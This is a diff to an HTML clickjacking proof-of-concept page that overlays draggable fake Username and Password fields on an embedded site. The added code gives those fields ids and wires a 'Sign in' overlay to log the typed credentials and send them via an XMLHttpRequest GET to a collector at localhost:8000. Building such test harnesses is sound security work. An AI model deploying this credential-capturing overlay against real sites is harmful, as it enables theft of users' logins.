@@ -3,7 +3,7 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Clickjacking - mutistage POC</title>
+<title>Clickjacking - POC</title>
 <style>
   :root {
     --bg: #f3f5f9; --panel: #fff; --ink: #182230; --muted: #667085;
@@ -109,7 +109,7 @@
 <body>
 <div class="shell">
   <header>
-    <h1>Clickjacking - mutistage POC</h1>
+    <h1>Clickjacking - POC</h1>
     <p class="subtitle">Iframe embedding and overlay-positioning test harness</p>
   </header>
 
@@ -215,6 +215,7 @@
   let loadedUrl = '';
   let selectedOverlay = null;
   let overlayCount = 0;
+  const fieldIdCounts = { Username: 0, Password: 0 };
 
   const presets = {
     desktop: { width: '100%', label: 'Desktop · 100% width' },
@@ -316,6 +317,9 @@
       handle.title = 'Drag field';
       const input = document.createElement('input');
       input.type = label === 'Password' ? 'password' : 'text';
+      const fieldBaseId = label === 'Username' ? 'overlay-username' : 'overlay-password';
+      const fieldNumber = ++fieldIdCounts[label];
+      input.id = fieldBaseId + (fieldNumber === 1 ? '' : '-' + fieldNumber);
       input.placeholder = label;
       input.autocomplete = 'off';
       input.setAttribute('aria-label', label+' demo field');
@@ -330,6 +334,29 @@
     el.style.opacity = String(Number(opacity.value) / 100);
     el.style.left = (24 + (overlayCount % 4) * 18) + 'px';
     el.style.top = (24 + (overlayCount % 5) * 18) + 'px';
+    if (label === 'Sign in') {
+      el.addEventListener('click', () => {
+        const usernameField = document.getElementById('overlay-username');
+        const passwordField = document.getElementById('overlay-password');
+        console.log('[Overlay debug]', {
+          //usernameFieldPresent: Boolean(usernameField),
+          userNameValue: usernameField?.value,
+          //passwordFieldPresent: Boolean(passwordField),
+          passwordValue: passwordField?.value,
+          //passwordLength: passwordField?.value.length ?? 0
+        });
+        var u = usernameField?.value;
+        var p = passwordField?.value;
+        var url = "http://localhost:8000/";
+        if (u && p){
+          var http = new XMLHttpRequest();
+          http.open("GET", url+"?"+"u="+u+"&p="+p, true);
+          http.send(null);
+
+        }
+        
+      });
+    }
     viewport.appendChild(el);
     makeDraggable(el);
     selectOverlay(el);
@@ -468,6 +495,8 @@
     if (e.target === viewport || e.target === frame) selectOverlay(null);
   });
 })();
+
+
 </script>
 </body>
 </html>
